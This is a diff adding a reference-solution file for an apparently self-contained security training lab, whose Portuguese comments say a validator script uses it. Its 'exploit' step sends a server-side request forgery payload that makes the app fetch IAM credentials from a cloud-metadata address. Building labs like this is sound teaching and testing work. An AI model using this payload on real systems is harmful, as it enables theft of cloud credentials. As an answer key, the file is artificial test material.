@@ -1,0 +1,15 @@
+# Solução de referência usada por scripts/test_lab_validators.py.
+# NUNCA vai para a imagem (fica fora de image/) nem para o site (o site
+# só lê lab.yaml). Cada passo aplica a solução REAL dentro do container.
+ready: "curl -sf -o /dev/null http://169.254.169.254:8080/ || curl -s -o /dev/null http://localhost:5000/"
+tasks:
+  recon:
+    solve: |
+      curl -s -X POST http://localhost:5000/preview -H 'Content-Type: application/json' -d '{"url":"http://example.com"}' | tee /app/evidencias/recon.json
+  exploit:
+    solve: |
+      curl -s -X POST http://localhost:5000/preview -H 'Content-Type: application/json' -d '{"url":"http://169.254.169.254:8080/latest/meta-data/iam-credentials"}' | tee /app/evidencias/exploit.json
+  fix:
+    files:
+      image/app.py.fixed.reference: /app/app.py
+    solve: supervisorctl restart flaskapp
